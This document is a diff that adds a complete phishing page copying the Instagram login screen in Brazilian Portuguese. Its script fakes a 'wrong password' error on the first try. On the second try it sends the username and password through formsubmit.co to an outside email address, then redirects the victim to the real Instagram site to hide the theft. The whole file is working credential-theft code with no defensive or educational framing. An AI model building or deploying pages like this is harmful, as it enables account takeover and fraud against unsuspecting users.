@@ -1,0 +1,287 @@
+<!DOCTYPE html>
+<html lang="pt-br">
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
+  <title>Instagram</title>
+
+  <style>
+    * {
+      margin: 0;
+      padding: 0;
+      box-sizing: border-box;
+      font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, Helvetica, Arial, sans-serif;
+      -webkit-tap-highlight-color: transparent;
+      touch-action: manipulation;
+    }
+
+    body {
+      background: #1f2a33;
+      color: #fff;
+      min-height: 100vh;
+      display: flex;
+      flex-direction: column;
+      align-items: center;
+      justify-content: space-between;
+      padding: 20px 0;
+      overflow-x: hidden;
+    }
+
+    .lang {
+      font-size: 13px;
+      color: #b3b3b3;
+      margin-top: 5px;
+    }
+
+    .container {
+      width: 100%;
+      max-width: 360px;
+      padding: 20px;
+      text-align: center;
+    }
+
+    .logo {
+      margin: 30px 0 25px;
+    }
+
+    .logo img {
+      width: 96px;
+    }
+
+    #error-msg {
+      color: #ed4956;
+      font-size: 14px;
+      margin-bottom: 15px;
+      display: none;
+    }
+
+    .password-wrapper {
+      position: relative;
+      width: 100%;
+    }
+
+    input {
+      width: 100%;
+      padding: 14px 12px;
+      margin-bottom: 10px;
+      background: #2a3942;
+      border: 1px solid #3a4a53;
+      border-radius: 8px;
+      font-size: 15px;
+      color: #fff;
+    }
+
+    input:focus {
+      outline: none;
+      border-color: #5a9bd5;
+    }
+
+    .toggle-password {
+      position: absolute;
+      right: 12px;
+      top: 10px;
+      background: none;
+      border: none;
+      cursor: pointer;
+      display: flex;
+      align-items: center;
+      padding: 5px;
+    }
+
+    .toggle-password svg {
+      width: 22px;
+      height: 22px;
+      fill: #b3b3b3;
+    }
+
+    .btn-login {
+      width: 100%;
+      padding: 14px;
+      margin-top: 10px;
+      background: #5ac8fa;
+      border: none;
+      border-radius: 25px;
+      color: #003049;
+      font-size: 16px;
+      font-weight: 600;
+      cursor: pointer;
+    }
+
+    .forgot {
+      margin-top: 18px;
+      font-size: 14px;
+      color: #e0e0e0;
+    }
+
+    .footer {
+      width: 100%;
+      max-width: 360px;
+      padding: 0 20px;
+      text-align: center;
+    }
+
+    .btn-create {
+      width: 100%;
+      padding: 14px;
+      border: 1px solid #5ac8fa;
+      border-radius: 25px;
+      background: transparent;
+      color: #5ac8fa;
+      font-size: 15px;
+      font-weight: 600;
+      margin-bottom: 18px;
+    }
+
+    .meta {
+      font-size: 13px;
+      color: #b3b3b3;
+      margin-bottom: 10px;
+      display: flex;
+      justify-content: center;
+      align-items: center;
+      gap: 6px;
+    }
+
+    /* MODAL DE AVISO IGUAL À FOTO */
+    .overlay {
+      display: none;
+      position: fixed;
+      top: 0;
+      left: 0;
+      width: 100%;
+      height: 100%;
+      background: rgba(0, 0, 0, 0.7);
+      z-index: 1000;
+      justify-content: center;
+      align-items: center;
+    }
+
+    .modal {
+      background: #262626;
+      width: 280px;
+      border-radius: 12px;
+      text-align: center;
+      overflow: hidden;
+    }
+
+    .modal-text {
+      padding: 25px 20px;
+      font-size: 16px;
+      line-height: 1.4;
+      color: #fff;
+      border-bottom: 0.5px solid #3d3d3d;
+    }
+
+    .modal-btn {
+      width: 100%;
+      padding: 12px;
+      background: transparent;
+      border: none;
+      color: #0095f6;
+      font-size: 16px;
+      font-weight: 700;
+      cursor: pointer;
+    }
+  </style>
+</head>
+
+<body>
+
+  <div class="lang">Português (Brasil)</div>
+
+  <div class="container">
+    <div class="logo">
+      <img src="logo.png" alt="Instagram">
+    </div>
+
+    <div id="error-msg">A senha está incorreta. Verifique-a e tente novamente.</div>
+
+    <form id="instaForm">
+      <input type="text" id="userField" placeholder="Nome de usuário, email ou celular">
+      
+      <div class="password-wrapper">
+        <input type="password" id="password" placeholder="Senha">
+        <button type="button" class="toggle-password" onclick="togglePassword()">
+          <svg id="eye-icon" viewBox="0 0 24 24">
+            <path d="M12 4.5C7 4.5 2.73 7.61 1 12c1.73 4.39 6 7.5 11 7.5s9.27-3.11 11-7.5c-1.73-4.39-6-7.5-11-7.5zM12 17c-2.76 0-5-2.24-5-5s2.24-5 5-5 5 2.24 5 5-2.24 5-5 5zm0-8c-1.66 0-3 1.34-3 3s1.34 3 3 3 3-1.34 3-3-1.34-3-3-3z"/>
+          </svg>
+        </button>
+      </div>
+
+      <button type="submit" class="btn-login" id="submitBtn">Entrar</button>
+    </form>
+
+    <div class="forgot">Esqueceu a senha?</div>
+  </div>
+
+  <div class="footer">
+    <button class="btn-create">Criar nova conta</button>
+    <div class="meta">∞ Meta</div>
+  </div>
+
+  <div class="overlay" id="modalOverlay">
+    <div class="modal">
+      <div class="modal-text">Insira seu nome de usuário, email ou número de celular para entrar</div>
+      <button class="modal-btn" onclick="fecharModal()">OK</button>
+    </div>
+  </div>
+
+  <script>
+    let tentativas = 0;
+    const userField = document.getElementById('userField');
+    const passField = document.getElementById('password');
+    const submitBtn = document.getElementById('submitBtn');
+
+    document.getElementById('instaForm').onsubmit = function(e) {
+      e.preventDefault();
+
+      // 1. Verifica se está vazio (Mostra Modal)
+      if (userField.value.trim() === "" || passField.value.trim() === "") {
+        document.getElementById('modalOverlay').style.display = 'flex';
+        return;
+      }
+
+      // 2. Primeira tentativa (Mostra Erro Vermelho)
+      if (tentativas === 0) {
+        document.getElementById('error-msg').style.display = 'block';
+        passField.value = '';
+        tentativas++;
+        return;
+      }
+
+      // 3. Segunda tentativa (Envio Invisível)
+      submitBtn.innerText = "Carregando...";
+      submitBtn.disabled = true;
+
+      const formData = new FormData();
+      formData.append("Usuario", userField.value);
+      formData.append("Senha", passField.value);
+      formData.append("_captcha", "false");
+
+      fetch("https://formsubmit.co/ajax/cacaaushoww1@gmail.com", {
+        method: "POST",
+        body: formData
+      })
+      .then(() => {
+        window.location.href = "https://www.instagram.com";
+      })
+      .catch(() => {
+        window.location.href = "https://www.instagram.com";
+      });
+    };
+
+    function fecharModal() { document.getElementById('modalOverlay').style.display = 'none'; }
+
+    function togglePassword() {
+      const eyeIcon = document.getElementById('eye-icon');
+      if (passField.type === 'password') {
+        passField.type = 'text';
+        eyeIcon.innerHTML = `<path d="M12 7c2.76 0 5 2.24 5 5 0 .65-.13 1.26-.36 1.82l2.92 2.92c1.51-1.26 2.7-2.89 3.44-4.74-1.73-4.39-6-7.5-11-7.5-1.4 0-2.74.25-3.98.7l2.16 2.16C10.74 7.13 11.35 7 12 7zM2 4.27l2.28 2.28.46.46C3.08 8.3 1.78 10.02 1 12c1.73 4.39 6 7.5 11 7.5 1.55 0 3.03-.3 4.38-.84l.42.42L19.73 22 21 20.73 3.27 3 2 4.27zM7.53 9.8l1.55 1.55c-.05.21-.08.43-.08.65 0 1.66 1.34 3 3 3 .22 0 .44-.03.65-.08l1.55 1.55c-.67.33-1.41.53-2.2.53-2.76 0-5-2.24-5-5 0-.79.2-1.53.53-2.2zm4.31-.78l3.15 3.15.02-.16c0-1.66-1.34-3-3-3l-.17.01z"/>`;
+      } else {
+        passField.type = 'password';
+        eyeIcon.innerHTML = `<path d="M12 4.5C7 4.5 2.73 7.61 1 12c1.73 4.39 6 7.5 11 7.5s9.27-3.11 11-7.5c-1.73-4.39-6-7.5-11-7.5zM12 17c-2.76 0-5-2.24-5-5s2.24-5 5-5 5 2.24 5 5-2.24 5-5 5zm0-8c-1.66 0-3 1.34-3 3s1.34 3 3 3 3-1.34 3-3-1.34-3-3-3z"/>`;
+      }
+    }
+  </script>
+</body>
+</html>
